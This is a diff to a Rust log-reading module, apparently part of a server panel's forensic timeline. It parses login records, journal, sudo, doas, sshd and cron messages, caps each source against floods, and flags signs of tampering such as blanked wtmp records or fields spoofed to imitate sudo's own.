@@ -11,12 +11,20 @@
 //!
 //! | Source | Read from |
 //! |---|---|
-//! | logins, boots, clock changes | wtmp (utmp(5) records, the rotated file too), or wtmpdb where it replaced it |
+//! | logins, boots, clock changes | wtmp (utmp(5) records), or wtmpdb where it replaced it |
 //! | refused logins | btmp |
-//! | sshd, sudo, su, account tools, cron, units, kernel | the journal; /var/log/auth.log or secure where there is none |
-//! | packages | dpkg.log, dnf.rpm.log, pacman.log |
+//! | sshd, sudo, doas, su, account tools, cron, at, units, kernel | the journal, and syslog's files (auth.log or secure, cron, kern.log) for the time before it begins |
+//! | packages | dpkg.log, dnf.rpm.log or dnf5.log, pacman.log |
 //! | files | statx(2) of /etc, the homes' dot files, temporary, local program and unit directories |
 //! | running programs | /proc |
+//!
+//! Of a log the parts that logrotate moved aside are read too, as far back as the window goes; the
+//! compressed ones aren't, which is said then.
+//!
+//! Every source has a limit, and each kind of event and each place a share of its own: somebody who is
+//! let in nowhere can still write ten thousand lines a minute, by trying to log in or by filling /tmp,
+//! and must not push out the one line that matters. What is kept is the newest, and [`Timeline::read`]
+//! says which limit was reached and from when on a source is whole.
 //!
 //! It only reads. A time stamp proves nothing by itself: root can set a file's times (T1070.006) and
 //! edit every log here (T1070.002), so what matters is where the sources disagree. The birth time and
@@ -26,8 +34,11 @@
 //! <https://timesketch.org/guides/user/import-from-json-csv/>), [`bodyfile`] what mactime(1) of The
 //! Sleuth Kit reads.
 
-use std::collections::{BTreeMap, HashMap};
+use std::collections::hash_map::Entry;
+use std::collections::{BTreeMap, HashMap, HashSet, VecDeque};
+use std::io::{Read, Seek, SeekFrom};
 use std::os::unix::fs::MetadataExt;
+use std::path::PathBuf;
 
 use serde::Serialize;
 
@@ -106,12 +117,14 @@ pub struct Event {
     pub why: String,
     /// How often it happened, where repeated events were folded into the first.
     pub times: usize,
+    /// When it happened last, where it did more than once (0: it didn't).
+    pub until: i64,
 }
 
 impl Event {
     /// An ordinary event.
     pub fn new(at: i64, source: Source, who: impl AsRef<str>, what: impl AsRef<str>, from: &str) -> Event {
-        Event { at, source, level: Level::Info, who: sanitize(who.as_ref()), what: sanitize(what.as_ref()), from: from.to_string(), why: String::new(), times: 1 }
+        Event { at, source, level: Level::Info, who: sanitize(who.as_ref()), what: sanitize(what.as_ref()), from: from.to_string(), why: String::new(), times: 1, until: 0 }
     }
 
     /// One that deserves a look, and why.
@@ -131,16 +144,40 @@ pub struct Timeline {
     pub to: i64,
     /// The events, oldest first.
     pub events: Vec<Event>,
-    /// Each source: how many events it gave, or why it couldn't be read.
+    /// Each source: how many events it gave, or why it couldn't be read, or not all of it.
     pub read: Vec<(String, Result<usize, String>)>,
-    /// The most events shown were reached: the oldest are left out.
+    /// The most events shown were reached: of some kinds the oldest are left out, and `read` says of
+    /// which, and from when on they are all there.
     pub cut: bool,
 }
 
-/// At most this many events are kept; the newest.
+/// At most this many events are kept.
 const MAX_EVENTS: usize = 20_000;
-/// At most this many files are looked at.
+/// At most this many files are looked at, fewer where their paths are longer than [`PATH`].
 const MAX_FILES: usize = 400_000;
+/// A path counts once more for each so many bytes of it: anybody can make files whose paths have thousands,
+/// and all of them are kept in memory.
+const PATH: usize = 256;
+/// At most this many bytes of one log are read, the parts moved aside included.
+const MAX_LOG: u64 = 64 << 20;
+/// At most this many messages are asked of the journal for each of [`ASKED`].
+const MAX_MESSAGES: usize = 50_000;
+
+/// How many each may have where all of them together may have `most`: who has fewer keeps everything, and
+/// the others share alike what is left.
+pub(super) fn share(sizes: &[usize], most: usize) -> usize {
+    let mut v = sizes.to_vec();
+    v.sort_unstable();
+    let mut left = most;
+    for (i, n) in v.iter().enumerate() {
+        let each = left / (v.len() - i);
+        if *n > each {
+            return each;
+        }
+        left -= n;
+    }
+    most
+}
 
 // ------------------------------------------------------------------------------- times
 
@@ -230,14 +267,19 @@ pub fn stamp(at: i64) -> String {
 
 // ------------------------------------------------------------------------------- login records
 
-/// The size of a utmp record on the 64-bit systems the panel runs on: ut_type at 0, ut_line[32] at 8,
-/// ut_user[32] at 44, ut_host[256] at 76, ut_tv at 340 (utmp(5)).
-const REC: usize = 384;
+/// The size of a utmp record, and where its time is: ut_type at 0, ut_line[32] at 8, ut_user[32] at 44,
+/// ut_host[256] at 76, ut_tv after them (utmp(5)). glibc keeps the 32-bit time of the older systems
+/// where a machine can run their programs, x86-64 and riscv64 among them; the others have a session and
+/// a time of 64 bits (__WORDSIZE_TIME64_COMPAT32 in bits/wordsize.h). The libc crate's utmpx is no help:
+/// musl's differs, and the files are glibc's.
+const RECORD: (usize, usize) = if cfg!(any(target_arch = "aarch64", target_arch = "s390x", target_arch = "loongarch64")) { (400, 344) } else { (384, 340) };
 
 /// The records of a wtmp or btmp file, oldest first: (type, line, user, host, time).
-fn records(bytes: &[u8]) -> Vec<(i16, String, String, String, i64)> {
+fn records(bytes: &[u8], (size, time): (usize, usize)) -> impl Iterator<Item = (i16, String, String, String, i64)> + '_ {
     let text = |b: &[u8]| String::from_utf8_lossy(&b[..b.iter().position(|c| *c == 0).unwrap_or(b.len())]).into_owned();
-    bytes.as_chunks::<REC>().0.iter().map(|r| (i16::from_ne_bytes([r[0], r[1]]), text(&r[8..40]), text(&r[44..76]), text(&r[76..332]), i64::from(u32::from_ne_bytes([r[340], r[341], r[342], r[343]])))).collect()
+    // the 32 bits are read without a sign, which lasts until 2106
+    let at = move |r: &[u8]| if size == 400 { r[time..].first_chunk().map_or(0, |b| i64::from_ne_bytes(*b).clamp(0, 1 << 40)) } else { r[time..].first_chunk().map_or(0, |b| i64::from(u32::from_ne_bytes(*b))) };
+    bytes.chunks_exact(size).map(move |r| (i16::from_ne_bytes([r[0], r[1]]), text(&r[8..40]), text(&r[44..76]), text(&r[76..332]), at(r)))
 }
 
 /// wtmp as events: logins, logouts (the end of a session says on which terminal), boots, shutdowns and
@@ -248,7 +290,7 @@ pub fn wtmp_events(bytes: &[u8], file: &str) -> Vec<Event> {
     let mut on: HashMap<String, String> = HashMap::new();
     let mut last = 0;
     let mut clock: Option<i64> = None;
-    for (kind, line, user, host, at) in records(bytes) {
+    for (kind, line, user, host, at) in records(bytes, RECORD) {
         if at == 0 && kind == 0 && last > 0 {
             out.push(Event::new(last, Source::Login, "", "a login record was blanked after this one", file).flag(Level::Alert, "records are only appended here: zeroes in the middle are the trace of a log cleaner (T1070.002)"));
             continue;
@@ -293,7 +335,7 @@ pub fn wtmp_events(bytes: &[u8], file: &str) -> Vec<Event> {
 /// the internet they are thousands.
 pub fn btmp_events(bytes: &[u8], file: &str, from: i64, to: i64, known: &[String]) -> Vec<Event> {
     let mut by: BTreeMap<(String, String), (i64, i64, usize)> = BTreeMap::new();
-    for (_, line, user, host, at) in records(bytes) {
+    for (_, line, user, host, at) in records(bytes, RECORD) {
         if at < from || at > to {
             continue;
         }
@@ -302,8 +344,8 @@ pub fn btmp_events(bytes: &[u8], file: &str, from: i64, to: i64, known: &[String
     }
     by.into_iter()
         .map(|((host, user), (first, last, n))| {
-            let mut e = Event::new(first, Source::Login, &user, format!("refused, from {host}{}", if n > 1 { format!(": {n} times until {}", stamp(last)) } else { String::new() }), file);
-            e.times = n;
+            let mut e = Event::new(first, Source::Login, &user, format!("{REFUSED}, from {host}"), file);
+            (e.times, e.until) = (n, if n > 1 { last } else { 0 });
             if n >= 5 && known.contains(&user) { e.flag(Level::Review, "somebody tries a name that exists here (T1110.001)") } else { e }
         })
         .collect()
@@ -319,6 +361,105 @@ fn judged(e: Event, c: &str) -> Event {
     }
 }
 
+/// How the text of a refused login begins, for [`refused`].
+const REFUSED: &str = "refused";
+
+/// Somebody was turned away: what a stranger can cause as often as he likes.
+fn refused(e: &Event) -> bool {
+    matches!(e.source, Source::Login | Source::Privilege) && [REFUSED, "SSH login refused", "SSH: too many attempts", "sudo refused", "doas refused"].iter().any(|p| e.what.starts_with(p))
+}
+
+/// Why sudo writes one of its lines, where it says so in front of the fields: a refusal, or only a
+/// complaint ("unable to open /run/sudo/ts/al : Permission denied"), after which the command can run.
+/// The refusals are those of sudo's plugins/sudoers (logging.c, sudoers.c, auth/pam.c).
+const REFUSALS: &[&str] = &[
+    "incorrect password attempt", "password is required", "NOT in sudoers", "NOT authorized", "not allowed", "rejected", "no tty", "unknown user", "unknown group", "invalid shell", "expired", "validation failure", "authentication error", "authentication failure", "management error", "approval failed",
+];
+
+/// What sudo wrote about one command. After "alice : " come, in this order and each only where there is
+/// one, the reason of a refusal or a complaint, HOST, TTY, CHROOT, PWD, USER, GROUP, TSID, ENV and COMMAND,
+/// as `NAME=value` with " ; " between them (new_logline in sudo's lib/eventlog/eventlog.c; sudo-rs has TTY,
+/// PWD, USER and COMMAND). Only control characters are escaped in a value, and the directory, the
+/// variables and the command are whatever the person chose: where a field stands there twice, one of them
+/// is made up, and the line is shown whole.
+fn sudo_event(at: i64, msg: &str, from: &str) -> Option<Event> {
+    const FIELDS: [&str; 9] = ["HOST=", "TTY=", "CHROOT=", "PWD=", "USER=", "GROUP=", "TSID=", "ENV=", "COMMAND="];
+    const TWICE: &str = "a directory, a variable or an argument imitates sudo's own fields, so who ran what can be read in two ways: look at the whole line (T1036)";
+    let clean = crate::report::process::line_without_secrets;
+    let ev = |who: &str, what: String| Event::new(at, Source::Privilege, who, what, from);
+    let (who, line) = msg.split_once(" : ")?;
+    let line = line.trim_start();
+    // a long line goes on in the next message
+    if let Some(more) = line.strip_prefix("(command continued) ") {
+        let e = judged(ev(who, format!("sudo, the rest of that command: {}", clean(more))), more);
+        return Some(if e.level != Level::Alert && (more.contains("COMMAND=") || more.contains(" ; USER=")) { e.flag(Level::Review, TWICE) } else { e });
+    }
+    let start = std::iter::once(0).chain(line.match_indices(" ; ").map(|(i, _)| i + 3)).find(|i| FIELDS.iter().any(|f| line[*i..].starts_with(f)))?;
+    let (reason, fields) = (line[..start].trim_end_matches(" ; "), &line[start..]);
+    // what a field holds, and whether it is there more than once
+    let field = |name: &str| {
+        let mut v = std::iter::once(0).chain(fields.match_indices(" ; ").map(|(i, _)| i + 3)).filter(|i| fields[*i..].starts_with(name)).map(|i| &fields[i + name.len()..]);
+        (v.next(), v.next().is_some())
+    };
+    let ((command, c2), (user, u2)) = (field("COMMAND="), field("USER="));
+    let command = command?;
+    let what = if c2 || u2 { fields.to_string() } else { command.to_string() };
+    let what = clean(&what);
+    if REFUSALS.iter().any(|r| reason.contains(r)) {
+        let why = if c2 || u2 { TWICE } else if reason.contains("password") { "no password, or a wrong one: the command didn't run (T1548.003)" } else { "refused: the account may not do that, and the command didn't run (T1548.003)" };
+        return Some(ev(who, format!("sudo refused ({reason}): {what}")).flag(Level::Review, why));
+    }
+    if !reason.is_empty() {
+        return Some(ev(who, format!("sudo complained ({reason}) about: {what}")));
+    }
+    if c2 || u2 {
+        let e = judged(ev(who, format!("sudo: {what}")), command);
+        return Some(if e.level == Level::Alert { e } else { e.flag(Level::Review, TWICE) });
+    }
+    let user = user.and_then(|u| u.split(" ; ").next()).map(|u| format!(" as {u}")).unwrap_or_default();
+    Some(judged(ev(who, format!("sudo{user}: {what}")), command))
+}
+
+/// What OpenDoas wrote (doas.c, pam.c): "alice ran command /bin/sh as root from /home/alice", "command not
+/// permitted for alice: /bin/sh", "failed auth for alice". Command and directory are the person's own words.
+fn doas_event(at: i64, msg: &str, from: &str) -> Option<Event> {
+    let clean = crate::report::process::line_without_secrets;
+    let ev = |who: &str, what: String| Event::new(at, Source::Privilege, who, what, from);
+    if let Some((who, c)) = msg.strip_prefix("command not permitted for ").and_then(|r| r.split_once(": ")) {
+        return Some(ev(who, format!("doas refused: {}", clean(c))).flag(Level::Review, "the account may not do that, and the command didn't run (T1548.003)"));
+    }
+    if let Some(who) = msg.strip_prefix("failed auth for ") {
+        return Some(ev(who, "doas: wrong password".into()));
+    }
+    let (who, rest) = msg.split_once(" ran command ")?;
+    let mut v = rest.match_indices(" as ").filter_map(|(i, a)| rest[i + a.len()..].split_once(' ').filter(|(_, r)| r.starts_with("from /")).map(|(u, _)| (u, &rest[..i])));
+    let (user, c) = v.next()?;
+    if v.next().is_some() {
+        let e = judged(ev(who, format!("doas: {}", clean(rest))), rest);
+        return Some(if e.level == Level::Alert { e } else { e.flag(Level::Review, "a directory or an argument imitates doas's own words, so who ran what can be read in two ways (T1036)") });
+    }
+    Some(judged(ev(who, format!("doas as {user}: {}", clean(c))), c))
+}
+
+/// Who and from where in sshd's "Failed password for [invalid user ]NAME from ADDRESS port N ssh2[: KEY]"
+/// (auth_log in auth.c): the name, the address, what follows "ssh2: ", and another address that could be
+/// meant. The name is what a stranger typed, up to 100 characters with blanks among them, so it can hold a
+/// whole such ending itself: the last one in the message is sshd's own. Only a certificate's name in KEY
+/// can imitate one after it, and then both are said.
+fn caller(msg: &str) -> Option<(&str, &str, &str, Option<&str>)> {
+    let rest = msg.split_once(" for ")?.1;
+    let rest = rest.strip_prefix("invalid user ").unwrap_or(rest);
+    let end = |(i, from): (usize, &str)| {
+        let (host, after) = rest[i + from.len()..].split_once(' ')?;
+        let after = after.strip_prefix("port ")?.trim_start_matches(|c: char| c.is_ascii_digit());
+        Some((&rest[..i], host, after.strip_prefix(" ssh2").unwrap_or(after)))
+    };
+    let ends: Vec<(&str, &str, &str)> = rest.match_indices(" from ").filter_map(end).collect();
+    let (who, host, after) = *ends.last()?;
+    let other = ends.iter().map(|e| e.1).find(|h| *h != host).filter(|_| !matches!(after.trim(), "" | "[preauth]"));
+    Some((who, host, after.strip_prefix(": ").unwrap_or(""), other))
+}
+
 /// What one log message is, by the program that wrote it; None for the ones that say nothing about who
 /// did what.
 pub fn message(at: i64, program: &str, msg: &str, from: &str) -> Option<Event> {
@@ -329,37 +470,36 @@ pub fn message(at: i64, program: &str, msg: &str, from: &str) -> Option<Event> {
     let ev = |s, who: &str, what: String| Some(Event::new(at, s, who, what, from));
     match program {
         p if p.starts_with("sshd") => {
+            let doubt = |e: Event, other: Option<&str>| match other {
+                Some(o) => {
+                    let what = format!("{} (or from {o})", e.what);
+                    Event { what: sanitize(&what), ..e }.flag(Level::Review, "the name or the certificate imitates sshd's own words: either address can be the real one (T1036)")
+                }
+                None => e,
+            };
             if let Some(r) = msg.strip_prefix("Accepted ") {
-                let how = word(r);
-                let (who, host) = (field(" for "), field(" from "));
-                let key = r.split_once(": ").map(|(_, k)| format!(", key {k}")).unwrap_or_default();
-                let e = Event::new(at, Source::Login, &who, format!("SSH login with {how} from {host}{key}"), from);
-                return Some(if who == "root" { e.flag(Level::Review, "root logged in over the network: usually nobody should have to (T1078.003)") } else { e });
+                let (who, host, key, other) = caller(msg)?;
+                let e = Event::new(at, Source::Login, who, format!("SSH login with {} from {host}{}", word(r), if key.is_empty() { String::new() } else { format!(", key {key}") }), from);
+                return Some(doubt(if who == "root" { e.flag(Level::Review, "root logged in over the network: usually nobody should have to (T1078.003)") } else { e }, other));
             }
-            if let Some(rest) = msg.strip_prefix("Failed ") {
-                let who = after("invalid user ").map(word).unwrap_or_else(|| field(" for "));
-                return ev(Source::Login, &who, format!("SSH login refused ({}) from {}{}", word(rest), field(" from "), if msg.contains("invalid user") { ", no such account" } else { "" }));
+            if let Some(r) = msg.strip_prefix("Failed ") {
+                let (who, host, _, other) = caller(msg)?;
+                let known = if msg.contains(" for invalid user ") { ", no such account" } else { "" };
+                return Some(doubt(Event::new(at, Source::Login, who, format!("SSH login refused ({}) from {host}{known}", word(r)), from), other));
             }
             if msg.contains("maximum authentication attempts exceeded") {
-                return ev(Source::Login, &field(" for "), format!("SSH: too many attempts from {}", field(" from ")));
+                let (who, host, ..) = caller(msg)?;
+                return ev(Source::Login, who, format!("SSH: too many attempts from {host}"));
             }
             None
         }
-        "sudo" | "doas" | "sudo-rs" => {
-            let who = word(msg.trim_start_matches("pam_unix(sudo:auth): ").trim_start());
-            if let Some(c) = after("COMMAND=") {
-                let user = field("USER=");
-                let e = Event::new(at, Source::Privilege, &who, format!("sudo as {user}: {}", crate::report::process::line_without_secrets(c)), from);
-                if msg.contains("NOT in sudoers") || msg.contains("command not allowed") {
-                    return Some(e.flag(Level::Review, "refused: the account may not do that (T1548.003)"));
-                }
-                return Some(judged(e, c));
+        "sudo" | "sudo-rs" => {
+            if msg.starts_with("pam_") {
+                return if msg.contains("authentication failure") { ev(Source::Privilege, &field("ruser="), "sudo: wrong password".into()) } else { None };
             }
-            if msg.contains("authentication failure") {
-                return ev(Source::Privilege, &field("ruser="), "sudo: wrong password".into());
-            }
-            None
+            sudo_event(at, msg, from)
         }
+        "doas" => doas_event(at, msg, from),
         "su" | "su-l" | "runuser" => {
             let to = after("(to ").map(|r| r.split(')').next().unwrap_or("").to_string())?;
             let who = msg.split_once(") ").map(|(_, r)| word(r)).unwrap_or_default();
@@ -368,30 +508,41 @@ pub fn message(at: i64, program: &str, msg: &str, from: &str) -> Option<Event> {
             }
             ev(Source::Privilege, &who, format!("su to {to}"))
         }
-        "pkexec" | "polkitd" if msg.contains("COMMAND=") || msg.contains("Executing command") => ev(Source::Privilege, &word(msg), format!("polkit: {}", ellipsize(msg, 200))),
-        "useradd" | "adduser" => {
-            if msg.starts_with("new user: ") {
-                let (n, uid) = (after("name=").map(word).unwrap_or_default(), field("UID="));
-                let e = Event::new(at, Source::Account, &n, format!("account made (UID {uid}, shell {})", after("shell=").map(word).unwrap_or_default()), from);
-                return Some(if uid == "0" { e.flag(Level::Alert, "a second account with UID 0 is root under another name (T1136.001)") } else { e.flag(Level::Review, "a new account: expected? (T1136.001)") });
-            }
-            None
+        "pkexec" | "polkitd" if msg.contains("COMMAND=") || msg.contains("Executing command") => ev(Source::Privilege, &word(msg), format!("polkit: {}", ellipsize(&crate::report::process::line_without_secrets(msg), 200))),
+        "useradd" | "adduser" if msg.starts_with("new user: ") => {
+            let (n, uid) = (field("name="), field("UID="));
+            let e = Event::new(at, Source::Account, &n, format!("account made (UID {uid}, shell {})", field("shell=")), from);
+            Some(if uid == "0" { e.flag(Level::Alert, "a second account with UID 0 is root under another name (T1136.001)") } else { e.flag(Level::Review, "a new account: expected? (T1136.001)") })
         }
-        "usermod" | "gpasswd" | "groupmems" => {
-            let what = ellipsize(msg, 160);
-            let grown = msg.contains("add '") || msg.contains("added by");
-            let e = Event::new(at, Source::Account, after("add '").map(word).unwrap_or_default(), &what, from);
-            let strong = ["sudo", "wheel", "docker", "lxd", "disk", "root", "adm", "shadow"].iter().any(|g| msg.contains(&format!("'{g}'")) || msg.contains(&format!("group {g}")));
-            Some(if grown && strong { e.flag(Level::Review, "that group leads to root (T1098.007)") } else { e })
+        // the same again for the file with the groups' passwords, /etc/gshadow
+        "useradd" | "adduser" | "usermod" | "gpasswd" | "groupmems" | "userdel" | "groupadd" | "groupdel" | "groupmod" if msg.contains("shadow group") || msg.contains("/etc/gshadow") => None,
+        "useradd" | "adduser" if !msg.starts_with("add '") => None,
+        // shadow's usermod.c, useradd.c and gpasswd.c: "add 'bob' to group 'sudo'", "user bob added by root to group
+        // wheel", "members of group wheel set by root to bob"
+        "useradd" | "adduser" | "usermod" | "gpasswd" | "groupmems" => {
+            let who = after("user '").or_else(|| after("add '")).or_else(|| after("delete '")).map(|r| r.split('\'').next().unwrap_or("").to_string()).unwrap_or_else(|| msg.strip_prefix("user ").map(word).unwrap_or_default());
+            let e = Event::new(at, Source::Account, who, ellipsize(msg, 160), from);
+            if msg.contains(" UID from '") && msg.ends_with(" to '0'") {
+                return Some(e.flag(Level::Alert, "an account with UID 0 is root under another name (T1098)"));
+            }
+            let group = msg.rsplit_once(" group ").map(|(_, r)| word(r)).unwrap_or_default();
+            let can = crate::sys::users::privileged(&group);
+            let grown = msg.contains("add '") || msg.contains(" added by ") || msg.starts_with("members of group ") || msg.starts_with("administrators of group ");
+            Some(if grown && !can.is_empty() { e.flag(Level::Review, &format!("the group {group}: {can} (T1098.007)")) } else { e })
         }
         "userdel" | "groupadd" | "groupdel" | "groupmod" | "chage" | "chfn" | "chsh" => ev(Source::Account, &after("name=").or_else(|| after("user '")).map(word).unwrap_or_default(), ellipsize(msg, 160)),
         "passwd" | "chpasswd" | "unix_chkpwd" if msg.contains("password changed for") => ev(Source::Account, &field("password changed for "), "password changed".into()),
-        p if matches!(p.to_ascii_lowercase().as_str(), "cron" | "crond" | "anacron" | "atd") => {
-            let who = msg.strip_prefix('(').and_then(|r| r.split(')').next()).unwrap_or("").to_string();
-            let c = after(" CMD (").map(|c| c.trim_end_matches(')')).or_else(|| after("Job `").and_then(|r| r.split('\'').next()))?;
-            let e = Event::new(at, Source::Job, &who, format!("ran: {}", crate::report::process::line_without_secrets(c)), from);
-            Some(judged(e, c))
+        // cron and cronie: "(root) CMD (/usr/local/bin/backup)"; cronie's program calls itself CROND as it runs a job
+        p if matches!(p.to_ascii_lowercase().as_str(), "cron" | "crond") => {
+            let who = msg.strip_prefix('(').and_then(|r| r.split(')').next()).unwrap_or("");
+            let c = after(" CMD (")?;
+            let c = c.strip_suffix(')').unwrap_or(c).trim();
+            Some(judged(Event::new(at, Source::Job, who, format!("ran: {}", crate::report::process::line_without_secrets(c)), from), c))
         }
+        // "Job `cron.daily' started", and once more as it ends
+        "anacron" => ev(Source::Job, "", format!("ran: {}", after("Job `")?.split_once("' started")?.0)),
+        // Red Hat's at: "Starting job 5 (a0000501c2b1f7) for user 'root' (0)"; Debian's says nothing
+        "atd" => ev(Source::Job, after(" for user '")?.split('\'').next().unwrap_or(""), format!("ran: at job {}", word(msg.strip_prefix("Starting job ")?))),
         "kernel" => {
             let s = |l, why: &str| Some(Event::new(at, Source::Kernel, "", ellipsize(msg, 200), from).flag(l, why));
             if msg.contains("module verification failed") || msg.contains("loading out-of-tree module") {
@@ -423,10 +574,23 @@ pub fn message(at: i64, program: &str, msg: &str, from: &str) -> Option<Event> {
     }
 }
 
-/// The programs whose messages say who did what.
-const PROGRAMS: &[&str] = &[
-    "sshd", "sshd-session", "sshd-auth", "sudo", "sudo-rs", "doas", "su", "su-l", "pkexec", "polkitd", "useradd", "adduser", "usermod", "userdel", "groupadd", "groupdel", "groupmod", "gpasswd", "groupmems", "passwd", "chpasswd", "chage", "chsh", "chfn", "CRON", "cron", "crond",
-    "anacron", "atd",
+/// What the journal is asked for, each by itself, so that a flood of one (refused logins, a firewall that
+/// logs every packet it drops) leaves the others whole: the events it gives, what it is, and the programs
+/// whose messages say who did what (none: systemd's units, by [`UNITS`], and the kernel).
+const ASKED: &[(Source, &str, &[&str])] = &[
+    (Source::Login, "sshd", &["sshd", "sshd-session", "sshd-auth"]),
+    (Source::Privilege, "sudo and su", &["sudo", "sudo-rs", "doas", "su", "su-l", "pkexec", "polkitd"]),
+    (Source::Account, "the account tools", &["useradd", "adduser", "usermod", "userdel", "groupadd", "groupdel", "groupmod", "gpasswd", "groupmems", "passwd", "chpasswd", "chage", "chsh", "chfn"]),
+    (Source::Job, "scheduled jobs", &["CRON", "cron", "CROND", "crond", "anacron", "atd"]),
+    (Source::Service, "units", &[]),
+    (Source::Kernel, "the kernel", &[]),
+];
+/// Where syslog writes the same into files (rsyslog's rules on Debian, Ubuntu and the Red Hat family): the
+/// events, and the names in /var/log, of which the first that is there counts.
+const FILES: &[(&[Source], &[&str])] = &[
+    (&[Source::Login, Source::Privilege, Source::Account], &["auth.log", "secure"]),
+    (&[Source::Job], &["cron", "cron.log", "syslog", "messages"]),
+    (&[Source::Kernel], &["kern.log", "messages", "syslog"]),
 ];
 /// systemd's own messages by their IDs (sd-messages.h): what each says.
 const UNITS: &[(&str, &str, Level)] = &[
@@ -465,60 +629,238 @@ pub fn journal_event(line: &str) -> Option<Event> {
     message(at, &program, &get("MESSAGE"), "journal")
 }
 
-/// The journal's part of the window.
-fn journal(ctx: &Ctx, from: i64, to: i64) -> Result<Vec<Event>, String> {
+/// What the journal gave of one kind.
+struct Told {
+    source: Source,
+    label: &'static str,
+    events: Vec<Event>,
+    /// When the oldest message that was read was written, if there was one.
+    oldest: Option<i64>,
+    /// Why this isn't all of it: there were more than [`MAX_MESSAGES`], or too long ones, or journalctl didn't
+    /// get to its end.
+    part: Option<String>,
+}
+
+/// How journalctl is asked for one of [`ASKED`]: the newest messages first (-r), because -n together with
+/// --since keeps the oldest entries up to systemd 254 and the newest since 255.
+fn question(source: Source, programs: &[&str], from: i64, to: i64) -> Vec<String> {
+    let mut argv: Vec<String> = ["journalctl", "-q", "--no-pager", "-o", "json", "-r", "-n"].map(String::from).into();
+    argv.extend([MAX_MESSAGES.to_string(), format!("--since=@{from}"), format!("--until=@{to}"), "--output-fields=MESSAGE,MESSAGE_ID,SYSLOG_IDENTIFIER,_COMM,UNIT,USER_UNIT,COREDUMP_EXE".into()]);
+    match source {
+        Source::Service => argv.extend(UNITS.iter().map(|(i, ..)| format!("MESSAGE_ID={i}"))),
+        Source::Kernel => argv.push("_TRANSPORT=kernel".into()),
+        _ => argv.extend(programs.iter().map(|p| format!("SYSLOG_IDENTIFIER={p}"))),
+    }
+    argv
+}
+
+/// The journal's part of the window, one kind after the other.
+fn journal(ctx: &Ctx, from: i64, to: i64) -> Result<Vec<Told>, String> {
     if !ctx.have("journalctl") {
         return Err("journalctl isn't here".into());
     }
-    let (since, until) = (format!("--since=@{from}"), format!("--until=@{to}"));
-    let ids: Vec<String> = UNITS.iter().map(|(i, ..)| format!("MESSAGE_ID={i}")).collect();
-    let who: Vec<String> = PROGRAMS.iter().map(|p| format!("SYSLOG_IDENTIFIER={p}")).collect();
-    let mut argv = vec!["journalctl", "-q", "--no-pager", "-o", "json", "-n", "200000", &since, &until, "--output-fields=MESSAGE,MESSAGE_ID,SYSLOG_IDENTIFIER,_COMM,UNIT,USER_UNIT,COREDUMP_EXE"];
-    argv.extend(who.iter().map(String::as_str));
-    argv.push("+");
-    argv.extend(ids.iter().map(String::as_str));
-    argv.extend(["+", "_TRANSPORT=kernel"]);
-    let o = ctx.cmd_metadata(&argv);
-    if !o.ok() && o.out.is_empty() {
-        return Err(o.reason());
+    let mut out: Vec<Told> = Vec::new();
+    for (source, label, programs) in ASKED {
+        let argv = question(*source, programs, from, to);
+        let o = ctx.cmd_once(&argv.iter().map(String::as_str).collect::<Vec<_>>());
+        let n = o.out.matches('\n').count();
+        let part = if n >= MAX_MESSAGES {
+            Some(format!("only the newest {MAX_MESSAGES} messages were read"))
+        } else if !o.ok() {
+            Some(o.reason())
+        } else if !o.out.is_empty() && !o.out.ends_with('\n') {
+            // no more than so much of a program's output is kept, and the messages can be very long ones
+            Some(format!("its messages are so long that only the newest {n} were read"))
+        } else {
+            None
+        };
+        let mut events: Vec<Event> = o.out.lines().filter_map(journal_event).collect();
+        events.reverse();
+        out.push(Told { source: *source, label, events, oldest: o.out.lines().rev().find_map(journal_time), part });
     }
-    Ok(o.out.lines().filter_map(journal_event).collect())
+    match out.iter().find_map(|t| t.part.clone()) {
+        Some(why) if out.iter().all(|t| t.oldest.is_none() && t.part.is_some()) => Err(why),
+        _ => Ok(out),
+    }
 }
 
-/// /var/log/auth.log or secure as events, where there is no journal: the ISO stamps rsyslog writes by
-/// default now, or the traditional ones.
+/// When a line of `journalctl -o json` was written.
+fn journal_time(line: &str) -> Option<i64> {
+    let v: serde_json::Value = serde_json::from_str(line).ok()?;
+    Some(v.get("__REALTIME_TIMESTAMP")?.as_str()?.parse::<i64>().ok()? / 1_000_000)
+}
+
+/// Whether the journal has anything from before `from`, so that what it says of the time after is all there was.
+/// Only the system's own journal counts (--system): an account's can go back for years where the system's was
+/// cut to its size limit.
+fn journal_reaches(ctx: &Ctx, from: i64) -> bool {
+    ctx.have("journalctl") && !ctx.cmd(&["journalctl", "-q", "--system", "--no-pager", "-o", "json", "-r", "-n", "1", &format!("--until=@{from}"), "--output-fields=MESSAGE_ID"]).out.trim().is_empty()
+}
+
+/// The stamp a line of syslog's begins with, and the rest of it: the ISO stamps rsyslog writes by default
+/// now, or the traditional ones.
+fn syslog_line(l: &str, now: i64) -> Option<(i64, &str)> {
+    if l.as_bytes().first().is_some_and(u8::is_ascii_digit) {
+        let (t, rest) = l.split_once(' ')?;
+        Some((moment(t, now)?, rest))
+    } else {
+        Some((syslog_moment(l.get(..15)?, now)?, l.get(16..)?))
+    }
+}
+
+/// /var/log/auth.log, secure and the like as events. rsyslog can write a line that comes again as "message
+/// repeated 5 times: [ … ]".
 pub fn syslog_events(text: &str, file: &str, now: i64) -> Vec<Event> {
     text.lines()
         .filter_map(|l| {
-            let iso = l.as_bytes().first().is_some_and(u8::is_ascii_digit);
-            let (at, rest) = if iso { l.split_once(' ').and_then(|(t, r)| Some((moment(t, now)?, r)))? } else { (syslog_moment(l.get(..15)?, now)?, l.get(16..)?) };
+            let (at, rest) = syslog_line(l, now)?;
             // host program[pid]: message
             let (_, rest) = rest.split_once(' ')?;
             let (tag, msg) = rest.split_once(": ")?;
-            message(at, tag.split('[').next().unwrap_or(tag), msg, file)
+            let again = msg.trim().strip_prefix("message repeated ").and_then(|r| r.split_once(" times: [ ")).and_then(|(n, m)| Some((n.parse::<usize>().ok()?, m.strip_suffix(']')?)));
+            let (times, msg) = again.unwrap_or((1, msg));
+            let e = message(at, tag.split('[').next().unwrap_or(tag), msg, file)?;
+            Some(if times > 1 { Event { times, until: at, ..e } } else { e })
         })
         .collect()
 }
 
+// ------------------------------------------------------------------------------- logs on the disk
+
+/// The last `most` bytes of a log or a history, and how many bytes there are before them. Its access time
+/// stays as it is.
+pub(super) fn end_of(root: &Root, path: &str, most: u64) -> std::io::Result<(Vec<u8>, u64)> {
+    let mut f = super::hash::open_quietly(&root.p(path))?;
+    let before = f.metadata()?.len().saturating_sub(most);
+    f.seek(SeekFrom::Start(before))?;
+    let mut b = Vec::new();
+    f.take(most).read_to_end(&mut b)?;
+    Ok((b, before))
+}
+
